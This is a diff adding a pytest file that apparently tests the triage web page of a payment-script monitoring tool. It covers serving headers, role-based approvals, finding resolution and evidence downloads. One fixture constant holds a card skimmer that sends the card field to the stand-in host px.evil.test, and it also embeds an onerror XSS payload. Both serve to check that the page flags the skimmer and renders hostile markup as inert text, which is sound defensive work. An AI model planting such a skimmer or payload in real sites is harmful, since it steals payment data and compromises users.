@@ -1,0 +1,391 @@
+"""The triage page: how it is served, and how it behaves in a real browser.
+
+The browser tests need Chromium (opt in: ``SENTINEL_TEST_BROWSER=1``, as for the renderer;
+``SENTINEL_TEST_BROWSER_PATH`` picks a Chromium other than Playwright's own). The page only
+talks to the API over HTTP, so a real server on SQLite with API keys on is enough here.
+"""
+
+from __future__ import annotations
+
+import json
+import re
+import threading
+import time
+from collections.abc import Iterator
+from concurrent.futures import ThreadPoolExecutor
+from dataclasses import dataclass
+from pathlib import Path
+from typing import Any
+
+import httpx
+import pytest
+import uvicorn
+from fastapi.testclient import TestClient
+from playwright.sync_api import Browser, Page, expect, sync_playwright
+
+from script_sentinel import evidence
+from script_sentinel.app import create_app
+from script_sentinel.config import Settings
+from script_sentinel.db.models import ApiKeyRole
+from script_sentinel.triage_ui import SECURITY_HEADERS
+from tests.conftest import FixtureSite
+from tests.test_api_auth import _issue
+from tests.test_render import browser as needs_browser
+from tests.test_render import browser_path
+
+ASSETS = Path(__file__).parent.parent / "src" / "script_sentinel" / "triage_ui"
+
+# --- Serving ------------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    ("path", "media_type"),
+    [
+        ("/triage", "text/html; charset=utf-8"),
+        ("/triage/app.js", "text/javascript; charset=utf-8"),
+        ("/triage/app.css", "text/css; charset=utf-8"),
+    ],
+)
+def test_assets_are_served_with_their_headers(
+    client: TestClient, path: str, media_type: str
+) -> None:
+    response = client.get(path)
+    assert response.status_code == 200
+    assert response.headers["content-type"] == media_type
+    for name, value in SECURITY_HEADERS.items():
+        assert response.headers[name] == value
+
+    etag = response.headers["etag"]
+    for sent in (etag, f"W/{etag}", f'"other", {etag}'):
+        unchanged = client.get(path, headers={"If-None-Match": sent})
+        assert unchanged.status_code == 304
+        assert unchanged.content == b""
+        assert unchanged.headers["etag"] == etag
+    assert client.get(path, headers={"If-None-Match": '"old"'}).status_code == 200
+
+
+def test_the_page_has_no_inline_code_and_only_relative_urls(client: TestClient) -> None:
+    page = client.get("/triage").text
+    assert not re.search(r"<style|\sstyle=|\son\w+=|<script(?![^>]*\ssrc=)", page)
+    urls = re.findall(r'(?:href|src)="([^"]+)"', page)
+    assert sorted(urls) == ["data:,", "triage/app.css", "triage/app.js"]
+
+
+def test_the_script_never_builds_html_from_strings() -> None:
+    """The policy's trusted types refuse these at run time; this keeps them out of the
+    source too, so a refactor can't lean on an HTML sink the policy would then block."""
+    source = (ASSETS / "app.js").read_text()
+    for sink in ("innerHTML", "outerHTML", "insertAdjacentHTML", "document.write", "eval("):
+        assert sink not in source
+    # Absolute API URLs would bypass a proxy's path prefix.
+    assert '"/v1' not in source
+    assert "`/v1" not in source
+
+
+def test_the_page_can_be_turned_off(database_url: str) -> None:
+    app = create_app(Settings(database_url=database_url, triage_ui_enabled=False))
+    with TestClient(app) as client:
+        assert client.get("/triage").status_code == 404
+        assert client.get("/triage/app.js").status_code == 404
+        assert client.get("/v1/sites").status_code == 200
+
+
+def test_serving_the_page_grants_nothing(database_url: str) -> None:
+    app = create_app(Settings(database_url=database_url, auth_mode="api_key"))
+    with TestClient(app) as client:
+        assert client.get("/triage").status_code == 200
+        assert client.get("/v1/sites").status_code == 401
+        # Not part of the API: the OpenAPI document doesn't list it.
+        paths = client.get("/openapi.json").json()["paths"]
+        assert not [path for path in paths if path.startswith("/triage")]
+
+
+# --- In a browser -------------------------------------------------------------------------
+
+WIDGET = "(function(){window.q=[];q.push('load');})();\n"
+# A change that both exfiltrates and carries markup: if the page ever parsed data as HTML,
+# the <img> would appear (and its handler would set a flag the test checks).
+SKIMMER = (
+    "(function(){window.q=[];q.push('load');"
+    "document.querySelector('form').addEventListener('submit',function(){"
+    "var c=document.querySelector('input[name=card]').value;"
+    "new Image().src='https://px.evil.test/c?d='+btoa(c);});"
+    "var t='</pre><img src=x onerror=\"window.pwned=1\">';})();\n"
+)
+
+
+@dataclass
+class Sentinel:
+    """A running API with a shop to triage: three keys and a vendor script that changed."""
+
+    url: str
+    keys: dict[str, str]
+    shop: FixtureSite
+    cdn: FixtureSite
+
+    def call(self, method: str, path: str, **kwargs: Any) -> httpx.Response:
+        headers = {"Authorization": f"Bearer {self.keys['admin']}"}
+        return httpx.request(method, f"{self.url}{path}", headers=headers, timeout=30, **kwargs)
+
+    def scripts(self) -> list[dict[str, Any]]:
+        listed: list[dict[str, Any]] = self.call("GET", "/v1/sites/shop/scripts").json()["scripts"]
+        return listed
+
+    def findings(self) -> list[dict[str, Any]]:
+        listed: list[dict[str, Any]] = self.call("GET", "/v1/sites/shop/findings").json()[
+            "findings"
+        ]
+        return listed
+
+
+@pytest.fixture
+def sentinel(sqlite_url: str, fixture_site: FixtureSite, cdn: FixtureSite) -> Iterator[Sentinel]:
+    # Playwright keeps an event loop running on this thread, and _issue starts its own.
+    with ThreadPoolExecutor(max_workers=1) as pool:
+        keys = {
+            role.value: pool.submit(_issue, sqlite_url, f"{role.value}-key", role).result()
+            for role in ApiKeyRole
+        }
+    app = create_app(Settings(database_url=sqlite_url, auth_mode="api_key"))
+    server = uvicorn.Server(uvicorn.Config(app, port=0, log_level="warning"))
+    thread = threading.Thread(target=server.run, daemon=True)
+    thread.start()
+    deadline = time.monotonic() + 10
+    while not server.started:
+        assert time.monotonic() < deadline, "the server did not start"
+        time.sleep(0.01)
+    port = server.servers[0].sockets[0].getsockname()[1]
+    running = Sentinel(f"http://127.0.0.1:{port}", keys, fixture_site, cdn)
+
+    vendor = cdn.url("/sdk/widget.js")
+    cdn.set("/sdk/widget.js", WIDGET, content_type="text/javascript")
+    fixture_site.page(
+        "/checkout",
+        f'<form><input name="card"></form><script src="{vendor}"></script><script>pay();</script>',
+    )
+    site = {"name": "shop", "allowed_origins": [fixture_site.origin]}
+    assert running.call("POST", "/v1/sites", json=site).status_code == 201
+    page = {"url": fixture_site.url("/checkout"), "payment_page": True}
+    assert running.call("POST", "/v1/sites/shop/pages", json=page).status_code == 201
+    assert running.call("POST", "/v1/sites/shop/scans").status_code == 201
+    cdn.set("/sdk/widget.js", SKIMMER, content_type="text/javascript")
+    assert running.call("POST", "/v1/sites/shop/scans").status_code == 201
+    yield running
+    server.should_exit = True
+    thread.join(timeout=10)
+
+
+@pytest.fixture(scope="module")
+def browser() -> Iterator[Browser]:
+    path = browser_path()
+    with sync_playwright() as playwright:
+        chromium = playwright.chromium.launch(executable_path=path)
+        yield chromium
+        chromium.close()
+
+
+@pytest.fixture
+def page(browser: Browser, sentinel: Sentinel) -> Iterator[Page]:
+    context = browser.new_context(accept_downloads=True)
+    context.set_default_timeout(10_000)
+    tab = context.new_page()
+    errors: list[str] = []
+    tab.on("pageerror", lambda error: errors.append(str(error)))
+    # A policy violation (a blocked style, a refused HTML sink) shows up on the console.
+    tab.on(
+        "console",
+        lambda message: (
+            errors.append(message.text)
+            if message.type == "error" and "Failed to load resource" not in message.text
+            else None
+        ),
+    )
+    yield tab
+    context.close()
+    assert errors == []
+
+
+def sign_in(page: Page, sentinel: Sentinel, role: str, *, remember: bool = False) -> None:
+    page.goto(f"{sentinel.url}/triage")
+    expect(page.locator("#notice")).to_contain_text("Paste an API key")
+    page.get_by_label("API key or token").fill(sentinel.keys[role])
+    if remember:
+        page.get_by_label("Keep for this tab").check()
+    page.get_by_role("button", name="Connect").click()
+    expect(page.get_by_role("button", name="Sign out")).to_be_visible()
+
+
+@needs_browser
+def test_a_wrong_key_is_refused_and_the_page_shows_why(page: Page, sentinel: Sentinel) -> None:
+    page.goto(f"{sentinel.url}/triage")
+    page.get_by_label("API key or token").fill("sst_not-a-real-key")
+    page.get_by_role("button", name="Connect").click()
+    expect(page.locator("#notice")).to_contain_text("Couldn't sign in")
+    expect(page.locator("#main")).to_be_hidden()
+    expect(page.get_by_role("button", name="Connect")).to_be_visible()
+
+
+@needs_browser
+def test_an_admin_approves_and_rejects_pending_scripts(page: Page, sentinel: Sentinel) -> None:
+    sign_in(page, sentinel, "admin")
+    vendor = sentinel.cdn.url("/sdk/widget.js")
+    rows = page.locator("#approvals-list .row")
+    expect(rows).to_have_count(2)
+    expect(page.locator("#count-approvals")).to_have_text("2")
+    rows.filter(has_text=vendor).click()
+
+    detail = page.locator("#approvals-detail")
+    expect(detail.locator("h2")).to_have_text(vendor)
+    # The heuristics' verdict on what the body does, and the finding it raised.
+    expect(detail.locator(".inspection")).to_contain_text("skimmer")
+    expect(detail.locator(".related")).to_contain_text("Script changed")
+    # A justification is required before anything is sent.
+    detail.get_by_role("button", name="Approve").click()
+    expect(detail.locator(".result")).to_have_text("A justification is required.")
+    assert {s["status"] for s in sentinel.scripts()} == {"pending"}
+
+    detail.get_by_label("Reason for rejecting").fill("Posts card numbers to px.evil.test.")
+    detail.get_by_role("button", name="Reject").click()
+    expect(page.locator("#notice")).to_contain_text(f"Rejected {vendor} as admin-key.")
+    expect(rows).to_have_count(1)
+    expect(page.locator("#count-approvals")).to_have_text("1")
+
+    # The inline block is left, and selected.
+    inline = sentinel.shop.url("/checkout#inline-1")
+    expect(detail.locator("h2")).to_have_text(inline)
+    detail.get_by_label("Justification").fill("Our own checkout code.")
+    detail.get_by_label("Approval scope").select_option("pinned")
+    detail.get_by_role("button", name="Approve").click()
+    expect(page.locator("#notice")).to_contain_text(f"Approved {inline} as admin-key.")
+    expect(page.locator("#approvals-list")).to_contain_text("Nothing waits for a decision")
+
+    decided = {s["locator"]: s for s in sentinel.scripts()}
+    assert (decided[vendor]["status"], decided[vendor]["decided_by"]) == ("rejected", "admin-key")
+    assert decided[inline]["justification"] == "Our own checkout code."
+    newest = sentinel.call("GET", "/v1/sites/shop/audit").json()["events"][:2]
+    assert [(e["action"], e["actor"]) for e in newest] == [
+        ("script.approved", "admin-key"),
+        ("script.rejected", "admin-key"),
+    ]
+
+    page.get_by_role("tab", name="Inventory").click()
+    table = page.locator("#inventory")
+    expect(table).to_contain_text("2 scripts: 1 approved, 1 rejected")
+    expect(table).to_contain_text("Posts card numbers to px.evil.test.")
+
+
+@needs_browser
+def test_a_reader_sees_everything_and_the_api_refuses_its_changes(
+    page: Page, sentinel: Sentinel
+) -> None:
+    sign_in(page, sentinel, "reader")
+    detail = page.locator("#approvals-detail")
+    detail.get_by_label("Justification").fill("Looks fine to me.")
+    detail.get_by_role("button", name="Approve").click()
+    expect(detail.locator(".result")).to_contain_text("has the reader role; this needs admin")
+    expect(detail.get_by_role("button", name="Approve")).to_be_enabled()
+    assert {s["status"] for s in sentinel.scripts()} == {"pending"}
+
+
+@needs_browser
+def test_a_finding_shows_the_skimmer_as_text_and_is_worked_to_resolved(
+    page: Page, sentinel: Sentinel
+) -> None:
+    sign_in(page, sentinel, "operator", remember=True)
+    page.get_by_role("tab", name="Findings").click()
+    # One tab at a time: the layout's display rules must not override [hidden].
+    expect(page.locator("#tab-approvals")).to_be_hidden()
+    expect(page.locator("#tab-findings")).to_be_visible()
+    rows = page.locator("#findings-list .row")
+    expect(rows).to_have_count(1)
+    expect(page.locator("#count-findings")).to_have_text("1")
+    [finding] = sentinel.findings()
+    assert finding["kind"] == "script.changed"
+
+    # The worst finding is selected, and the address names it.
+    detail = page.locator("#findings-detail")
+    expect(detail.locator("h2")).to_contain_text("Script changed")
+    expect(detail.locator("h2 .badge")).to_have_text("critical")
+    assert page.url.endswith(f"#/shop/findings/{finding['id']}")
+    expect(detail).to_contain_text("px.evil.test")
+    added = detail.locator(".hunk .added")
+    expect(added.first).to_be_visible()
+    # The hostile markup is on screen as characters, and nothing was built from it.
+    expect(detail.locator(".diff")).to_contain_text('<img src=x onerror="window.pwned=1">')
+    assert page.locator("#findings-detail img").count() == 0
+    assert page.evaluate("window.pwned") is None
+
+    detail.get_by_role("button", name="Explain").click()
+    expect(detail.locator(".explanation")).to_contain_text("Recommendation:")
+
+    detail.get_by_role("button", name="Acknowledge").click()
+    expect(page.locator("#notice")).to_contain_text("Finding acknowledged.")
+    expect(detail.locator("dl")).to_contain_text("operator-key")
+    # Resolving needs a note; then the finding leaves the default (active) list.
+    detail.get_by_role("button", name="Resolve").click()
+    expect(detail.locator(".result")).to_have_text("Say what was done to resolve it.")
+    detail.get_by_label("Note").fill("Vendor key rotated; script rejected.")
+    detail.get_by_role("button", name="Resolve").click()
+    expect(page.locator("#notice")).to_contain_text("Finding resolved.")
+    expect(page.locator("#findings-list")).to_contain_text("No findings match.")
+    expect(page.locator("#count-findings")).to_have_text("")
+    [resolved] = sentinel.findings()
+    assert (resolved["status"], resolved["status_changed_by"]) == ("resolved", "operator-key")
+    assert resolved["status_note"] == "Vendor key rotated; script rejected."
+
+    # A link to the finding opens it after a reload: the key was kept for this tab.
+    page.reload()
+    expect(detail.locator("h2")).to_contain_text("Script changed")
+    expect(detail.get_by_role("button", name="Reopen")).to_be_visible()
+
+    page.get_by_role("button", name="Sign out").click()
+    page.reload()
+    expect(page.locator("#main")).to_be_hidden()
+    expect(page.locator("#notice")).to_contain_text("Paste an API key")
+
+
+@needs_browser
+def test_the_evidence_report_downloads_exactly_as_served(page: Page, sentinel: Sentinel) -> None:
+    sign_in(page, sentinel, "reader")
+    page.get_by_role("tab", name="Evidence").click()
+    page.get_by_role("button", name="Build report").click()
+    report = page.locator("#evidence")
+    expect(report).to_contain_text("6.4.3")
+    expect(report).to_contain_text("not signed")
+    expect(report).to_contain_text("intact")
+    expect(report.locator(".checks .fail").first).to_be_visible()
+
+    with page.expect_download() as json_download:
+        page.get_by_role("button", name="Download JSON").click()
+    saved = Path(json_download.value.path()).read_text()
+    doc = json.loads(saved)
+    stamp = doc["period"]["until"][:10]
+    assert json_download.value.suggested_filename == f"evidence-shop-{stamp}.json"
+    assert evidence.verify_document(doc) == []
+    assert doc["site"]["name"] == "shop"
+
+    with page.expect_download() as md_download:
+        page.get_by_role("button", name="Download Markdown").click()
+    assert md_download.value.suggested_filename.endswith(".md")
+    assert "6.4.3" in Path(md_download.value.path()).read_text()
+
+
+@needs_browser
+def test_a_slow_answer_never_draws_over_a_newer_one(page: Page, sentinel: Sentinel) -> None:
+    sign_in(page, sentinel, "reader")
+    page.get_by_role("tab", name="Findings").click()
+    expect(page.locator("#findings-list .row")).to_have_count(1)
+
+    held: list[Any] = []
+    page.route("**/v1/sites/shop/findings?status=resolved*", lambda route: held.append(route))
+    page.get_by_label("Status").select_option("resolved")
+    page.get_by_label("Status").select_option("open")
+    expect(page.locator("#findings-list .row")).to_have_count(1)
+    # The stale "resolved" answer (no findings) arrives last and is dropped.
+    deadline = time.monotonic() + 5
+    while not held:
+        assert time.monotonic() < deadline
+        page.wait_for_timeout(20)
+    held[0].fulfill(status=200, json={"site": "shop", "findings": []})
+    page.wait_for_timeout(200)
+    expect(page.locator("#findings-list .row")).to_have_count(1)
